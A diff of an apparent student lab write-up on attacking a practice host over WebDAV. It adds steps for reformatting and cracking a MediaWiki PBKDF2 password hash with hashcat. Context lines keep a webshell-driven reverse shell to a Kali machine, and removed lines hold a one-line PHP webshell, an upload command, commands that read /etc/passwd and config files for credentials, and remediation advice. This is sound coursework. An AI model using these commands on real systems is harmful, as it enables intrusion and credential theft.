@@ -148,52 +148,29 @@ SELECT * FROM users;
 
 <img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/43ec5733-4741-4fd1-9220-38069a6c2a54" />
 
-One-liner via webshell:
-```bash
-curl "http://10.0.5.25/webdav/shell.php?cmd=mysql+-u+[user]+-p[pass]+[dbname]+-e+'SELECT+*+FROM+users;'"
-```
+Copy the pippin hash into a txt file on kali machine
 
-**What to look for:** A `users` table with a username field and a hashed password field. The hash format will differ from Linux shadow (`$6$`) — likely bcrypt (`$2y$`), phpBB MD5 (`$P$`), or plain MD5.
+`:pbkdf2:sha512:30000:64:7zMbdjXKrFDDq4CRF5q9ow==:49ImFWdWRVz2dCDsJPj+P0Xovz153VenjKk7npuK7u5xgo21IUh+eY0QH8fQxdH/Cjx3zxZyQcfNChAnP11GNg==`
+
+You need to reformat the hash so it actually works with hashcat. This link [here](https://forum.hashkiller.io/index.php?threads/25-reward-need-help-in-formatting-modifying-mediawiki-pbkdf2-sha512-hashes.32787/) showed me how to do it So in this case, I took out the "pbkdf2" and the "64" from the hash. Leaving just the parts hashcat needs.
+
+I made a new file called hash.txt which it's contents looked like this:
+
+`sha512:30000:7zMbdjXKrFDDq4CRF5q9ow==:49ImFWdWRVz2dCDsJPj+P0Xovz153VenjKk7npuK7u5xgo21IUh+eY0QH8fQxdH/Cjx3zxZyQcfNChAnP11GNg==`
+
+Also, in the interest of time I used our professor's hint to shorten the rockyou.txt list down significantly, they said the password begins with a lowercase p so I ran:
+
+`grep '^p' rockyou.txt > rockyou1.txt`
 
 ---
 
 ## Phase 5: Advanced Hash Cracking
 
 ### Step 9 — Crack the Hash with Hashcat
-
-**Identify the hash type:**
 ```bash
-hashid '[paste hash here]'
+# Crack with rockyoushort
+hashcat -m 12100 -a 0 -w 3 -o pippincracked.txt hash.txt rockyou1.txt
 ```
-
-| Hash format | Hashcat `-m` | Algorithm |
-|---|---|---|
-| `$2y$` or `$2b$` | `-m 3200` | bcrypt |
-| `$P$` | `-m 400` | WordPress/phpBB MD5 |
-| 32-char hex | `-m 0` | Plain MD5 |
-| 40-char hex | `-m 100` | SHA-1 |
-| `$apr1$` | `-m 1600` | Apache MD5 |
-```bash
-# Save hash to file
-echo '[full hash string]' > pippin-hash.txt
-
-# Crack with rockyou (adjust -m to match your hash type)
-hashcat -m 3200 -a 0 pippin-hash.txt /usr/share/wordlists/rockyou.txt
-
-# If using mask (password starts with lowercase 'p'):
-hashcat -m 3200 -a 3 pippin-hash.txt p?l?l?l?l?l?l?l
-
-# Show result after cracking
-hashcat -m 3200 pippin-hash.txt --show
-```
-
-**Tips:**
-- bcrypt is intentionally slow — expect a couple of hours on a VM. Run on a physical machine or use `--status` to monitor progress.
-- Press `s` for status, `p` to pause, `q` to quit.
-- The password starts with lowercase `p` and is in rockyou.txt.
-
----
-
 
 ---
 
@@ -209,61 +186,3 @@ curl "http://10.0.5.25/webdav/shell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/[KALI
 You'll receive an interactive shell running as `www-data`.
 
 ---
-
-## Deliverable 10 — Tech Journal & Reflection
-
-### Full Command Reference
-```bash
-# Recon
-sudo nmap -sV -sC -p- -T4 10.0.5.25 -oN pippin-scan.txt
-curl -I http://10.0.5.25
-dirb http://10.0.5.25 -r
-
-# WebDAV exploitation
-curl -X OPTIONS http://10.0.5.25/webdav/ -v
-curl -T dylan_test.txt http://10.0.5.25/webdav/dylan_test.txt
-echo '<?php system($_GET["cmd"]); ?>' > shell.php
-curl -T shell.php http://10.0.5.25/webdav/shell.php
-curl "http://10.0.5.25/webdav/shell.php?cmd=whoami"
-curl "http://10.0.5.25/webdav/shell.php?cmd=cat+/etc/passwd"
-
-# Loot config
-curl "http://10.0.5.25/webdav/shell.php?cmd=find+/var/www+-name+'config*'"
-curl "http://10.0.5.25/webdav/shell.php?cmd=cat+/var/www/html/config.php"
-
-# Database
-mysql -u [user] -p[pass] -h localhost [dbname]
-
-# Hash cracking
-hashid '[hash]'
-hashcat -m [mode] -a 0 pippin-hash.txt /usr/share/wordlists/rockyou.txt
-hashcat -m [mode] pippin-hash.txt --show
-
-# Cleanup
-curl -X DELETE http://10.0.5.25/webdav/shell.php
-curl -X DELETE http://10.0.5.25/webdav/dylan_test.txt
-```
-
----
-
-### Admin Mistakes & Remediation
-
-**1. WebDAV enabled with no authentication**
-- *Mistake:* WebDAV was left open (or with default creds), allowing unauthenticated file uploads.
-- *Fix:* Disable WebDAV if not needed (`a2dismod dav dav_fs`). If required, enforce strong authentication and restrict upload directory to non-executable file types.
-
-**2. PHP execution in the WebDAV upload directory**
-- *Mistake:* Apache executed PHP files in the same directory as WebDAV uploads — making a `.php` upload instant RCE.
-- *Fix:* Add `php_admin_flag engine off` and `Options -ExecCGI` to the WebDAV directory block, or store uploads outside the web root entirely.
-
-**3. Database credentials in a world-readable config file**
-- *Mistake:* The web app stored its DB password in a PHP config file readable by `www-data`. Once RCE was achieved as `www-data`, reading the config was trivial.
-- *Fix:* Store credentials in environment variables or outside the web root. Restrict config file permissions appropriately.
-
-**4. MySQL database user over-privileged**
-- *Mistake:* The DB user had access to tables beyond what the application needed, enabling full enumeration of user data.
-- *Fix:* Principle of least privilege — grant only `SELECT/INSERT/UPDATE` on the specific tables the app uses. Never use `ALL PRIVILEGES` for application accounts.
-
-**5. Weak password stored with a crackable algorithm**
-- *Mistake:* The password hash in the database was crackable with rockyou.txt, meaning the underlying password was too common or too short.
-- *Fix:* Enforce a strong password policy and use bcrypt with cost ≥ 12 for password storage. Even with rockyou, high-cost bcrypt makes cracking take orders of magnitude longer on a VM.
